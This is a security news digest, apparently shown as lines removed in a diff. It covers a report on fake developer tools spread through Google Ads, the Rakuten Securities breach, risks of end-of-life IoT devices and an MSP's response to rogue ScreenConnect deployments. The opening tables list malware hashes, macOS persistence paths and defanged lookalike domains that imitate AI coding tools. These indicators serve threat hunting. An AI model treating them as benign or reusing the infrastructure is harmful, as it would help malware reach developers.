-JXA-chain x86-64 artifact or slice
-
-8b102288e25f98666dd2ccfdc26fb37ab17454488e997f496923c3f65983b499
-
-Final payload delivered by the analyzed application
-
-9732efd486aee9ccf668f263fcdacda9c3e2d78d8d5e82bf8ee11c98500f4431
-
-The JXA architecture-specific artifacts may be separate deliveries or slices of a universal parent. The available evidence does not resolve that relationship. Neither chain has a confirmed final malware-family attribution.
-
-Selected host artifacts
-
-These paths, filenames, bundle metadata and the user agent are contextual hunting leads. Correlate them with process and network activity rather than treating them as conclusive indicators on their own.
-
-Chain
-
-Artifact type
-
-Recorded value
-
-JXA
-
-Executable path
-
-~/Library/Application Support/com.apple.finder.cloud/Finder.app/Contents/MacOS/C8CB130D
-
-JXA
-
-Bundle identifier
-
-com.apple.finder.cloud
-
-JXA
-
-Marker file
-
-.brewhome
-
-DayNote sample
-
-Temporary helper path
-
-${TMPDIR:-/tmp}/daynote-helper-run.sh
-
-DayNote sample
-
-Retrieved shell script
-
-~/Library/Caches/DayNote/updates/remote.sh
-
-DayNote sample
-
-Processed command script
-
-~/Library/Caches/DayNote/updates/commands.sh
-
-DayNote sample
-
-Log path
-
-~/Library/Logs/DayNote-helper.log
-
-DayNote sample
-
-User agent
-
-DayNote-helper
-
-Historical DNS and network context
-
-These historical domain-to-IP associations and service labels were recorded in the infrastructure summary. That summary does not specify a lookup date for each association. The table does not establish current resolution, current ownership or the origin hosting provider for domains using a proxy or CDN. Shared service addresses should not be blocked on the basis of this table alone.
-
-Domain or domains
-
-Recorded address or addresses
-
-Associated network or service
-
-codex-notes[.]com
-
-172.67.207[.]84, 104.21.85[.]158
-
-Cloudflare edge service
-
-cli-desktop[.]com, cli-codex[.]com, swiftsaverfin[.]com, codex-desk[.]com, basequill9[.]com, stride25[.]com
-
-188.114.96[.]9, 188.114.97[.]9
-
-Cloudflare edge service
-
-sic180[.]com
-
-104.21.42[.]112, 172.67.161[.]165
-
-Cloudflare edge service
-
-claud-tips[.]com
-
-172.67.141[.]199, 104.21.27[.]67
-
-Cloudflare edge service
-
-codex-craft[.]com
-
-172.67.211[.]129, 104.21.77[.]205
-
-Cloudflare edge service
-
-plume-compass[.]com
-
-104.21.2[.]14, 172.67.128[.]145
-
-Cloudflare edge service
-
-claude-tools[.]com
-
-172.67.187[.]156, 104.21.89[.]16
-
-Cloudflare edge service
-
-storageprofiler[.]com
-
-172.236.51[.]169
-
-Akamai Connected Cloud
-
-nomeibrew[.]com
-
-193.187.151[.]195
-
-M247
-
-pirloz[.]com
-
-188.114.96[.]9, 188.114.97[.]9
-
-Cloudflare edge service
-
-The post Threat Actors Abuse Suspected Compromised Google Ads Accounts to Target Developers with Fake Tools appeared first on Cato Networks.
-
-### [Rakuten Securities Breach Could Impact 15 Million Customers](https://www.infosecurity-magazine.com/news/rakuten-securities-breach-15/)
-2026-11-19 · Infosecurity Magazine
-Evidence: press · single source · full text
-
-> The firm, which is part of Japanese tech conglomerate Rakuten Group, issued an apology to customers on November 17, stating that it first discovered unauthorized access to its...
-
-One of Japan’s leading online brokerages has revealed a major breach of customer account data which could impact nearly 16 million people.
-
-Tokyo-headquartered Rakuten Securities allows retail investors to trade stocks, bonds, foreign exchange and other financial instruments.
-
-The firm, which is part of Japanese tech conglomerate Rakuten Group, issued an apology to customers on November 17, stating that it first discovered unauthorized access to its systems the day before.
-
-“As a result of our investigation, we confirmed that on Wednesday, November 11 some information managed within our test environment system may have been leaked to an external party,” it said. “We are continuing our investigation into the cause and detailed circumstances of the unauthorized access.”
-
-Read more on Japanese breaches: Japan’s GMO Internet Urges Customers to Disconnect PCs
-
-The securities giant said that branch/customer code, login ID, name, date of birth, address, phone number, email address, employer, withdrawal account details, annual income, asset information, and last login date for around 4.47 million accounts had been compromised.
-
-An even larger group of 11.25 million accounts had just their Rakuten Securities branch/customer code and login IDs taken, it added.
-
-The firm confirmed passwords, PINs and other information have not been taken and there’s no sign of unauthorized access to customer accounts.
-
-Security experts questioned why production data was allowed to be used in a test environment.
-
-“This isn’t some advanced security concept or something that requires sophisticated technology to address. It’s one of the most fundamental rules of protecting sensitive information, and yet we continue to see organizations make these mistakes,” argued Black Hills Information Security owner John Strand.ㅤ
-
-“The proper way to do this is to have separate development, testing, and staging environments, each with clearly defined security controls.”
-
-Rakuten Urges Passkey Adoption
-
-Rakuten Securities warned customers of follow-on phishing attempts, presumably trying to trick individuals into handing over their logins.
-
-It said over 90% of customers currently log in using phishing-resistant passkeys, and urged the remainder to switch to mitigate the risk of account takeover.
-
-Last year, regulator the Financial Services Agency (FSA) warned of a sharp increase in account hijacking at Japanese securities companies, with hackers making illegal trades of over 304 billion yen ($2bn).
-
-It claimed the hackers were attempting to manipulate the market by boosting the value of small-cap stocks that they own, in order to sell them at a bigger profit.
-
-Rakuten Securities’ woes come at the end of a bad year for Japanese companies, which have been hit by a string of data breaches and extortion attacks.
-
-They include Burger King (11 million customers), car rental company Times Car (6.6 million), karaoke giant Daiichi Kosho (8 million), and restaurant chain Yakiniku King (11 million).
-
-In October, GMO, a virtual desktop company popular with foreign-exchange traders told customers to disconnect their machines from the internet after being breached by ransomware actors.
-
-### [Nvidia adds possible hack to list of very bad things under investigation](https://news.google.com/rss/articles/CBMixwFBVV95cUxNNU9MNVdxOXpUZnFXMEhvbklsSXNyRlNfNXJGREp0N0JDZVlvUVVuZkMxbzEwc1g5c0RkTHQ2U2lFRHNYeGFvdEtGMnhRUWl5ZS1GX3pWTG5JNFBlM2VBYzVGSFlJZTMxOUV3RGNaZjU0d2pqSDhZUkY2aUhOQlUxSENXaXg5cTZUYkhWM0dMRlc1QWt1Q2JDLXhpT2ZxX0VaVmp5ZzZpVFRwSE45aDFLV3JuTW9QbHdYZGFlQk83UU44R3JuZTNF?oc=5)
-2026-11-19 · Google News: Trellix · Trellix
-Evidence: aggregator · single source · no text
-
-### [Nvidia Probes Possible Third-Party Breach as Ransomware Gang Sets Nov. 28 Leak Deadline](https://news.google.com/rss/articles/CBMidkFVX3lxTE9JWGU1LTEzNUFzOHVBQmhsckxWYzdyM19nMjlnbVRRRFV1T2JuTldFOUZvZE1tQW5SMzZUU2lZN0taRk9sT181eTZVcFAxUzk2M2V2NHN0Q2xnaDBWNVZKUUJqeTdJWDlQcjlhTm1TWWtWQjB0Mmc?oc=5)
-2026-11-19 · Google News: Trellix · Trellix
-Evidence: aggregator · aggregator only · no text
-
-### [My IoT devices are no longer supported – is my smart home safe?](https://www.welivesecurity.com/en/internet-of-things/iot-devices-no-longer-supported-smart-home-safe/)
-2026-11-19 · ESET WeLiveSecurity · ESET
-Evidence: first-party · single source · full text
-
-> That means it could be at risk of attacks that exploit newly found vulnerabilities
-
-Security updates are vital for any software-based product. That is as true of your home PC as it is the myriad of smart devices you now use in your everyday life: from fitness trackers to smart TVs, phones and lights. If those updates are no longer produced by manufacturers because the product has been officially retired, it could spell trouble. The device usually carries on working, but every vulnerability found from then on stays open for good.
-
-In France, hackers recently targeted unsupported IoT devices which controlled the temperature of supermarket refrigerators. By exploiting bugs that were not patched because the devices had reached end of life (EoL), the hackers increased the temperature inside, spoiling food and causing potentially tens of millions of euros’ worth of damage. Many of the controllers were end-of-life models that no longer received software or security updates, and one retail group expected losses of tens of millions of euros.
-
-Those were commercial systems run by maintenance firms, not smart-home gadgets. But the weakness they shared is the same one an unsupported camera, router or TV box brings into your home.
-
-Why it matters
-
-You might not notice if your smart device stops updating. It may continue to work for a time. But critical functionality could eventually become unavailable. The user experience will degrade. And most importantly, it will no longer receive security updates.
-
-When a device reaches end of life (EoL), the most important change is invisible: it stops receiving security updates. This means that any new vulnerabilities discovered in the product – by hackers or security researchers – will not get fixed. That provides an opportunity for bad actors to exploit them.
-
-They could do this in order to:
-
-Hijack your router to steal account passwords, bypass network security controls, and possibly redirect you to malicious/phishing sites
-
-Compromise a smart device (e.g., a smart TV) and use it as a stepping stone into your IT network, enabling them to steal sensitive information stored on your computer or account passwords
-
-Remotely control a smart door lock to access your property
-
-Hijack a smart camera to eavesdrop on your family, possibly putting it in physical danger and/or giving them access to footage with which to blackmail you
-
-Take over your smart devices and conscript them into a botnet to attack others. In March 2026, the US Department of Justice disrupted four IoT botnets comprised of at least three million devices, including DVRs, webcams, routers, and off-brand Android TV boxes. Back in 2023, ESET researchers found a kill switch that had been used to take down Mozi, one of the most prolific botnets out there.
-
-Some smart devices are more at risk than others. No-name Android TV boxes may contain insecure services, pre-installed malware or outdated operating systems that are exposed to exploitation. In June 2025, the FBI warned that these and other devices were being used as part of the BADBOX 2.0 botnet.
-
-What do I do when support ends?
-
-If a smart product is no longer supported and therefore not receiving software updates, its functionality may start to degrade and it will become more exposed to security risks. For those reasons it’s best to replace it as soon as possible. That’s especially true of routers which are your digital front door to the smart home. Cameras and smart locks or home alarms should also be prioritized for replacement once they reach EoL.
-
-However, sometimes it’s not even clear at the time of purchase how long a device will receive updates. A 2024 FTC study found that 89% of manufacturer web pages failed to disclose how long products would receive updates for. Your first port of call should be to record your model number and firmware version, and then check the manufacturer’s website for firmware release notes and EoL information. Be aware that the end of a warranty period doesn’t necessarily mean a vendor will stop providing updates. The details matter, as does the region in which you’re located.
-
-The end of a warranty doesn’t necessarily mean the end of updates, and a device can lose support while still under warranty. Where you live can make the answer easier to find. In the UK, manufacturers of consumer smart products have had to publish a minimum security update period since April 2024. In the EU, the Cyber Resilience Act will require manufacturers to declare a support period, generally of at least five years, once its main obligations apply in December 2027.
-
-How do I keep my smart home secure?
-
-Consider the following to optimize the security of your smart home:
-
-Start with the router: To slash the odds of your router getting hacked, ensure it’s on the latest firmware, and replace if it’s no longer supported. Also, replace default passwords with strong, unique credentials. Disable WPS and remote administration unless explicitly needed.
-
-Segment smart devices from the rest of your IT: Create a separate guest network for all IoT devices so that hackers have a much harder time using them as a stepping stone into your PCs. Block connections from these devices to your trusted computers.
-
-Switch on automatic updates: For devices that are still supported, auto updates will keep them current.
-
-Protect your accounts: Use unique, strong passwords for each smart home account, stored in a password manager. Add an extra layer of security by switching on multi-factor authentication (MFA) where available.
-
-Limit your risk exposure: Disable UPnP and port forwarding where appropriate. Steer clear of no-name Android boxes. Review your list of connected devices and router logs from time to time to check for anything suspicious.
-
-FAQs
-
-How long do smart home devices get security updates?
-
-It depends. It’s always best to look up your model number and firmware release notes on the manufacturer’s website.
-
-What happens when a smart device company shuts down its app or cloud?
-
-Functionality will start to degrade and the device will no longer receive security updates. That means it could be at risk of attacks that exploit newly found vulnerabilities.
-
-Is it safe to use a smart camera or router that no longer gets updates
-
-It is unadvisable as these are critical devices which are at a greater risk of compromise if they’re not receiving security updates. Your home router could be hijacked to redirect you to malicious sites, steal your passwords, and eavesdrop on your communications. And if hackers access your smart camera, it could put your family in physical danger.
-
-How do I know if my smart device is end of life?
-
-Check your model details and firmware version with the manufacturer’s website. If there’s no notice and the last firmware update was years ago, assume it’s no longer supported.
-
-Can hackers use my old smart TV or camera?
-
-Yes, depending on the vulnerability they exploit, it may allow them to remotely view live or recorded footage from your camera, and any info stored on a smart TV. Both could be used to gain a foothold in your home IT network. And both could be compromised and conscripted into a botnet to attack others.
-
-Are no-name Android TV boxes safe?
-
-Many aren’t. They’re more likely to contain insecure services/apps, pre-installed malware or outdated operating systems that are exposed to exploitation.
-
-### [KPMG Canada confirms cyber incident, unauthorized access to some clients' tax documents](https://news.google.com/rss/articles/CBMiugFBVV95cUxNdHBJTlVPV2tPVy1SX1piYW9ISU0zYk42NU9LWE14QmtRWXhScUxMWU9yc3Z2ZTMtWkl6eVZvejdoRklHdmY3MFFZNkFZWjFSaXRuWmdTMmQtZDVEblVaVzlhem1ES3E2Wm9FUno2OTRVQ1VHdDlYeGVWb2RkWnFoUlVaOFU4NkYzcjJZSUY5NHloX3dVVmNzT2h6QWtyWkxxS1laTXdBSDlybHlmVjBfaDh5YkpqNnhRbWc?oc=5)
-2026-11-19 · Google News: KPMG · KPMG
-Evidence: aggregator · aggregator only · no text
-
-### [KPMG Canada client documents accessed in cybersecurity breach, accounting firm says](https://news.google.com/rss/articles/CBMid0FVX3lxTE95SU9EbUdib1FPZDF0bDRyY1lBbXU4VmJ0eEgzaEk2Y25maTNQVG0yeVQydmlmcGNPREpCY1pLTWhndXRnbnQ5T2k1YnNkUWg3bjMwX25rSkRkc1NvZW9meC1Ra002ZFpPbDJqTDdhV2J4QUlCMzlv?oc=5)
-2026-11-19 · Google News: KPMG · KPMG
-Evidence: aggregator · aggregator only · no text
-
-### [KPMG Canada Breach: 0 Client Counts, 1 Statement](https://news.google.com/rss/articles/CBMikgFBVV95cUxQMGRQc1RON0ZvUWR2Rm9oOFlxZzVpZVo5N05KRW85LTYxQmVfNVQ5ekVjRVBxNmF5czRrR196WkpVVXBwUWRmMjY3RWxXNGdrMFpvZ2tVTEZ4YXo0MGVuQjU2TEp4Vml1TVJUNVZkc1RZX2poQVhQYVpVNUZZdFJpZDBsQnNUZW9na2ZVWUwxd2JUdw?oc=5)
-2026-11-19 · Google News: KPMG · KPMG
-Evidence: aggregator · aggregator only · no text
-
-### [KPMG Canada says client documents accessed in cybersecurity breach](https://news.google.com/rss/articles/CBMiuAFBVV95cUxPYjlLWmNQdUtIbllLUTZrUmZETllQWDIweHRNOUJwY3RqaGR6VlZkTlRBQnhsN21PQWxKQVp4RmlPTC1kdkZHb3YwSHdVZXN6Qjk0MzM1YnNmWkZhSVUxNmNnX2pYckZzWVhPN1dYOHZHQmVfWWFfV0M4cE5heG1oWndxaWplMVhuOGRyN2xKX2tialBaQ1M1ejNYSEFVVHJRMHVHVWNXaklZOWhQdTVvVmwzNG14ODJI?oc=5)
-2026-11-19 · Google News: KPMG · KPMG
-Evidence: aggregator · aggregator only · no text
-
-### [KPMG Canada hit by cybersecurity breach, client documents compromised](https://news.google.com/rss/articles/CBMirwFBVV95cUxONUszOHdqRUFEZFNTLV9kMm1rSnhadXZPV0lLZWVhZExjaEF0T0UtRURaczVyR3dZLVBFWERtSEFIZktuaGkzQ3VZajZBQ0VrV0Fnbk5KUUVHSkZsUUJDY21obmNWYUpEcHB1aTh0amtWUFhnZ01pQU05UV9DZHB6X3B1R3lpbHhHTW00VUFMUHpiWThtMkFUbDRNTFR2OU5kUjViSXlROG5SZ3ZmUHRN0gGrAUFVX3lxTE5DRlA2RFpNaWpPTDAzUGU0WXRvTzN3Rk5PWm85VFJpQzU0SXpyOHRkTkxWX290cHNPQVB6Z0N1cUd2YVZrUWpUMlQ0dkYzOWpIWWFvYm00dFJ2SEd2RmtlRmNadzE1WWhXTUU4QXA5WEE5ZjBJZEpNYzdYZWdKU3pXclhIdi12bUxUdDg3NFRGWkNmTi1nRi1wcUYzX3VJRjFKUEFzVmhhcV85bw?oc=5)
-2026-11-19 · Google News: KPMG · KPMG
-Evidence: aggregator · aggregator only · no text
-
-### [KPMG Canada confirms confidential client tax documents accessed in cybersecurity breach](https://news.google.com/rss/articles/CBMijgFBVV95cUxPU1Yyc1M3ZVZkWG1wQjEtZ3lXSnN6VDRZcXZoTEpBYXUyMTRNbmdJaHpQVDA3bDVzdzZDMnJCTmJqbjlaOU56TUttMUs0RnlneUl2TW9vOUxJYTdFS3FYUkxzbFZFcXE5b3MzdmhtamIzTURGT1FlcTlCckY3cTRBQWtQMzB5Z1FkV21lRUd3?oc=5)
-2026-11-19 · Google News: KPMG · KPMG
-Evidence: aggregator · aggregator only · no text
-
-### [RMM Alerts at 2 AM: An MSP and SOC Incident Response Story](https://www.huntress.com/blog/rmm-alerts-msp-soc-incident-response)
-2026-11-19 · Huntress Blog · Huntress
-Evidence: first-party · single source · full text
-
-> Once Huntress confirmed the attacker still had access, TruePath locked down the client's environment again and finished the cleanup it had started after the first incident
-
-Cybercriminals don't check the clock before they go hunting for gaps. In early September, a 2am alert in the Huntress Security Operations Center (SOC) flagged suspicious remote monitoring and management (RMM) activity. It was in the client network of a managed service provider (MSP), TruePath IT, and close to 1,000 endpoints were at risk. Twelve days later, the alert queue lit up again, indicating that the attacker still had access to the environment. These two incidents cost the client an estimated $3 million in downtime and a lot of stress.
-
-Learn how TruePath IT worked with Huntress to contain two rogue ScreenConnect deployments in less than two weeks, and how recovery plans shifted after the second incident was discovered.
-
-One account, nearly 1,000 "doors"
-
-In the initial incident, the attackers compromised an account with wide-reaching admin rights and used it to push out rogue ScreenConnect instances.
-
-Figure 1: Huntress internal communication to communicate with the partner and contain the incident
-
-ScreenConnect lets a technician take over a machine remotely to fix a problem, run scripts, and push updates. That's a great setup when it's your technician and a bad one when it's an attacker. This one put nearly 1,000 "doors" within reach of an unwanted intruder, and TruePath was responsible for the building.
-
-The Huntress SOC runs 24/7, so they isolated the affected endpoints and sent a critical incident report right away.
-
-Figure 2: Critical incident report from the Huntress SOC explaining the first rogue RMM incident
-
-Why TruePath IT asked for the SOC phone call anyway
-
-Tom Warren, Vice President of Operations at TruePath IT, stepped in just before 5am, to pick up where TruePath's CEO left off in handling the incident overnight. He had the incident report in hand, but asked for a phone call with the SOC anyway. The client would treat whatever he said next as final, so he wanted SOC support to talk through this specific incident and the impact of each decision.
-
-Figure 3: How partners and customers can request SOC support
-
-A SOC analyst was on a call in under 10 minutes, then joined a call with the client's IT director and stayed until the team felt ready to act. With the client's executive team closely watching the disruption, the IT director had solid, confirmed facts to carry up the chain as the incident response unfolded.
-
-The pressure to reopen without enough cleanup
-
-By the time the first wave of malicious activity had settled, the client had been down for about two days, and leadership wanted to know when business operations would return to normal.
-
-Rushing recovery on a compromised network is risky, often causing more damage. TruePath had a priority-user list ready and released machines in targeted batches. Under pressure from leadership, though, the client's team put some endpoints that were still compromised back into use before they were fully cleaned up.
-
-Groundhog Day, Rogue ScreenConnect Edition
-
-A second rogue ScreenConnect instance showed up in the same environment 12 days later, this time delivering what looked like a ransomware executable. The attacker had kept their foothold on endpoints that went back into production before they were ready.
-
-Once Huntress confirmed the attacker still had access, TruePath locked down the client's environment again and finished the cleanup it had started after the first incident.
-
-That meant telling the client's CEO, who had just spent days recovering, that systems were going offline again. Logistics deadlines were slipping, and nobody could use their machines to qualify orders.
-
-Trust, but Verify, One Endpoint at a Time
-
-After the second lockdown, nothing returned to production until the client's IT team verified remediation work for each affected endpoint and an executive gave verbal approval. The lesson learned was that there has to be clear evidence of recovery before going back into production mode. The reopening was slower, but the client never had to read a ransomware note.
-
-Pre-Game Your Next 2 am Alert
-
-These conversations are much easier to have before an incident than during one. Whether you run IT for your own company or manage it for clients, answer these questions ahead of time:
-
-If an active threat shows up, who's authorized to isolate the affected systems?
-
-Who makes the decisions, and can your IT or security team act right away, or does someone need to sign off first?
-
-Who communicates with leadership during an incident?
-
-How much downtime can the business tolerate?
-
-How quickly could you recover? Having backups doesn't automatically mean you can restore operations quickly.
-
-A few technical habits also shrink the room an attacker has to work with:
-
-Decide which remote access tools belong in your environment and block everything else by default.
-
-Watch what normally runs in your environment before you enforce anything, then clean up what shouldn't be there, like leftover software from a previous IT provider, a project, or a trial that never moved forward.
-
-Look at your network from the outside. Find which ports and services are exposed to the internet, and decide which need tighter protection, such as a hardened firewall policy.
-
-Watch the full livestream, "Inside the Incident: What Happens When Our SOC Calls", to learn what good SOC support at 2am looks like.
 
 ### [Supply chain resilience in a semiconductor-powered world](https://www.mckinsey.com/industries/semiconductors/our-insights/supply-chain-resilience-in-a-semiconductor-powered-world)
 n/d · McKinsey Insights · McKinsey
